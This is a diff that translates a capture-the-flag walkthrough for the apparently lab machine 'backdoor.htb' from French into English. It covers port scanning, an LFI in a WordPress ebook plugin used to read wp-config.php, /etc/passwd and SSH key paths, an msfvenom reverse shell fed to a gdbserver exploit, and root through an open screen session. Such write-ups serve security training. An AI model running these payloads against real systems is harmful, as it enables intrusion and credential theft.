@@ -33,21 +33,21 @@ layout:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (933).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (934).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn --min-rate 5000 10.10.11.125 -oG allPorts
@@ -55,15 +55,15 @@ nmap -p- --open -sS -n -Pn --min-rate 5000 10.10.11.125 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{E3B0575C-DF24-40E5-8B6C-8A6FB785B7A3}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Scanning open ports with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (22,80,1337)
+Using the extractPorts function to synthetically display open ports and copy them to the clipboard (22,80,1337)
 
 <figure><img src="../../../.gitbook/assets/image (935).png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap:**
+**Port version scan with Nmap:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p22,80,1337 10.10.11.125 -oN targeted
@@ -71,7 +71,7 @@ nmap -sCV -p22,80,1337 10.10.11.125 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (936).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP
+To resolve domain names into IP addresses via DNS, insert the domain name associated with its IP address into the `/etc/hosts` file.
 
 <figure><img src="../../../.gitbook/assets/image (937).png" alt=""><figcaption></figcaption></figure>
 
@@ -79,13 +79,13 @@ Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fi
 
 **Identification de WordPress :**
 
-Avec l'outil **WhatWeb**, le service sur le port 80 est identifié comme étant WordPress.
+With the **WhatWeb** tool, the service on port 80 is identified as WordPress.
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (938).png" alt=""><figcaption></figcaption></figure></div>
 
-**Énumeration des utilisateurs :**
+**User enumeration:**
 
-Un utilisateur valide (admin) est découvert via une attaque de force brute :
+A valid user (admin) is discovered via a brute force attack:
 
 <figure><img src="../../../.gitbook/assets/image (939).png" alt=""><figcaption></figcaption></figure>
 
@@ -95,9 +95,9 @@ wpscan --url http://backdoor.htb/ -e u
 
 <figure><img src="../../../.gitbook/assets/{B3BD7C39-E8C6-4781-A915-B897446509C8}.png" alt=""><figcaption></figcaption></figure>
 
-**Énumération des répertoires avec Gobuster :**
+**Enumeration of directories with Gobuster:**
 
-Recherche des répertoires :
+Directory search:
 
 ```bash
 gobuster dir -u http://backdoor.htb/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100
@@ -107,7 +107,7 @@ gobuster dir -u http://backdoor.htb/ -w /usr/share/SecLists/Discovery/Web-Conten
 
 ## Vulnerability Ebook-Download - LFI
 
-Recherche dans **wp-content/plugins** pour découvrir les plugins actifs :
+Search **wp-content/plugins** to discover active plugins:
 
 ```
 /wp-content/plugins
@@ -115,7 +115,7 @@ Recherche dans **wp-content/plugins** pour découvrir les plugins actifs :
 
 <figure><img src="../../../.gitbook/assets/image (951).png" alt=""><figcaption></figcaption></figure>
 
-Le plugin **ebook-download** présente une vulnérabilité LFI exploitée via :
+The **ebook-download** plugin presents an LFI vulnerability exploited via:
 
 ```
 /wp-content/plugins/ebook-download/filedownload.php?ebookdownloadurl=../../../wp-config.php
@@ -125,7 +125,7 @@ Le plugin **ebook-download** présente une vulnérabilité LFI exploitée via :
 
 <figure><img src="../../../.gitbook/assets/image (942).png" alt=""><figcaption></figcaption></figure>
 
-Cette requête permet de télécharger des fichiers arbitraires. En récupérant le fichier `wp-config.php`
+This query allows you to download arbitrary files. By recovering the `wp-config.php` file
 
 <figure><img src="../../../.gitbook/assets/image (943).png" alt=""><figcaption></figcaption></figure>
 
@@ -136,15 +136,15 @@ On obtient les informations suivantes :
 
 <figure><img src="../../../.gitbook/assets/image (944).png" alt=""><figcaption></figcaption></figure>
 
-Ces informations ne permettent pas de se connecter à l’interface `wp-admin`,
+This information does not allow you to connect to the `wp-admin` interface,
 
 <figure><img src="../../../.gitbook/assets/{714DDFEC-5841-4262-9B98-D4B640500219}.png" alt=""><figcaption></figcaption></figure>
 
 ## Exploitation LFI
 
-**Énumération des fichiers sensibles :**
+**Listing of sensitive files:**
 
-Lister les utilisateurs système via /etc/passwd :
+List system users via /etc/passwd:
 
 ```bash
 http://backdoor.htb/wp-content/plugins/ebook-download/filedownload.php?ebookdownloadurl=/etc/
@@ -152,22 +152,22 @@ http://backdoor.htb/wp-content/plugins/ebook-download/filedownload.php?ebookdown
 
 <figure><img src="../../../.gitbook/assets/image (945).png" alt=""><figcaption></figcaption></figure>
 
-Tentatives de récupération de la clé SSH privée de l'utilisateur `user` :
+Attempts to recover the private SSH key of user `user`:
 
 ```bash
 curl -s -X GET "http://backdoor.htb/wp-content/plugins/ebook-download/filedownload.php?ebookdownloadurl=/home/user/.ssh/id_rsa"
 curl -s -X GET "http://backdoor.htb/wp-content/plugins/ebook-download/filedownload.php?ebookdownloadurl=/home/user/.ssh/id_rsa.pub"
 ```
 
-Ces tentatives échouent probablement à cause des permissions restreintes sur ces fichiers.
+These attempts probably fail due to restricted permissions on these files.
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (946).png" alt=""><figcaption></figcaption></figure></div>
 
 ### **LFI - Proc**
 
-**Exploration du proc**
+**Process exploration**
 
-Création d’un script Python pour extraire les informations des processus en explorant `/proc/[PID]/cmdline` :
+Creating a Python script to extract process information by exploring `/proc/[PID]/cmdline`:
 
 ```python
 #!/usr/bin/python3
@@ -211,13 +211,13 @@ if __name__ == '__main__':
     makeRequest()
 ```
 
-En analysant les processus, le port 1337 est identifié comme un serveur **gdbserver**.
+By analyzing the processes, port 1337 is identified as a **gdbserver** server.
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (947).png" alt=""><figcaption></figcaption></figure></div>
 
 ## Port 1337 - gdbserver
 
-Un exploit pour gdbserver est disponible sur **Searchsploit** :
+An exploit for gdbserver is available on **Searchsploit**:
 
 <figure><img src="../../../.gitbook/assets/image (948).png" alt=""><figcaption></figcaption></figure>
 
@@ -227,19 +227,19 @@ Un exploit pour gdbserver est disponible sur **Searchsploit** :
 searchsploit -m linux/remote/50539.py
 ```
 
-1. Générer un shell inversé :
+1. Generate a reverse shell:
 
 ```bash
 msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.14.7 LPORT=443 PrependFork=true -o rev.bin
 ```
 
-2. Démarrer un listener sur le port 443 :
+2. Start a listener on port 443:
 
 ```bash
 nc -nvlp 443
 ```
 
-3. Exécuter l’exploit :
+3. Run the exploit:
 
 ```bash
 python3 exploit.py 10.10.11.125:1337 rev.bin
@@ -247,7 +247,7 @@ python3 exploit.py 10.10.11.125:1337 rev.bin
 
 <figure><img src="../../../.gitbook/assets/image (949).png" alt=""><figcaption></figcaption></figure>
 
-Traiter le shell interactif pour plus de stabilité :
+Process the interactive shell for more stability:
 
 ```bash
 script /dev/null -c bash
@@ -270,7 +270,7 @@ stty rows 44 columns 184
 
 #### Identification du binaire SUID
 
-Nous allons chercher les fichiers ayant le bit SUID activé sur le système en utilisant la commande suivante :
+We will search for files that have the SUID bit enabled on the system using the following command:
 
 ```bash
 find / -perm -4000 2>/dev/null
@@ -278,9 +278,9 @@ find / -perm -4000 2>/dev/null
 
 <figure><img src="../../../.gitbook/assets/image (930).png" alt=""><figcaption></figcaption></figure>
 
-#### Analyse des processus Screen
+#### Screen process analysis
 
-Pour examiner les processus liés à Screen en cours d'exécution, nous utilisons la commande suivante :
+To examine running Screen related processes, we use the following command:
 
 ```bash
 ps -aux | grep "screen"
@@ -288,7 +288,7 @@ ps -aux | grep "screen"
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (931).png" alt=""><figcaption></figcaption></figure></div>
 
-Nous trouvons le processus suivant en cours d'exécution :
+We find the following process running:
 
 {% code overflow="wrap" %}
 ```bash
@@ -296,7 +296,7 @@ Nous trouvons le processus suivant en cours d'exécution :
 ```
 {% endcode %}
 
-Le processus ci-dessus montre que Screen est configuré pour créer une session root si le dossier `/var/run/screen/S-root/` est vide. Grâce à cette configuration, nous pouvons exploiter Screen pour obtenir un accès root.
+The above process shows that Screen is configured to create a root session if the `/var/run/screen/S-root/` folder is empty. With this setup we can exploit Screen to gain root access.
 
 ```bash
 screen -x root/
@@ -304,7 +304,7 @@ screen -x root/
 
 ### Flag root.txt :)
 
-Après avoir accédé à la session Screen en tant que root, vous avez désormais les privilèges administrateur.
+After accessing the Screen session as root, you now have administrator privileges.
 
 <figure><img src="../../../.gitbook/assets/image (932).png" alt=""><figcaption></figcaption></figure>
 
